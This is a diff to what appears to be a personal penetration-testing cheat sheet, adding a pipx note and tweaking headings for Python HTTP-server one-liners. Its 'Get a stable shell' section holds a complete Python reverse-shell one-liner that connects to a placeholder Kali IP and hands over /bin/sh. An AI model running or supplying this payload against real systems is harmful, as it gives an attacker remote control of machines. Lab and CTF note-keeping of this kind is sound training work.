@@ -1,13 +1,19 @@
-# Adamantly scripts
+# Resources
+### pipx install PACKAGE
+This automatically creates a virtual environment, installs the package, and adds the package's associated applications (entry points) to a location on your PATH. For example, `pipx install pycowsay` makes the `pycowsay` command available globally, but sandboxes the pycowsay package in its own virtual environment. pipx never needs to run as sudo to do this.
+
+https://github.com/pypa/pipx
+
+### Adamantly scripts
 https://github.com/A1vinSmith/arbitrary-python
 
-# http server
+# Http server
 ### Python2
-`python -m SimpleHTTPServer 80` 80 is the default port
+`python -m SimpleHTTPServer 80` The default port is 80
 ### Python3
-`python3 -m http.server` the default is 8000
+`python3 -m http.server` The default port is 8000
 
-# Get a stable shell instead of phpbash
+# Get a stable shell
 1. Another netcat listener for the below
 ```
 python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("<Kali IP>",7777));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"]);'
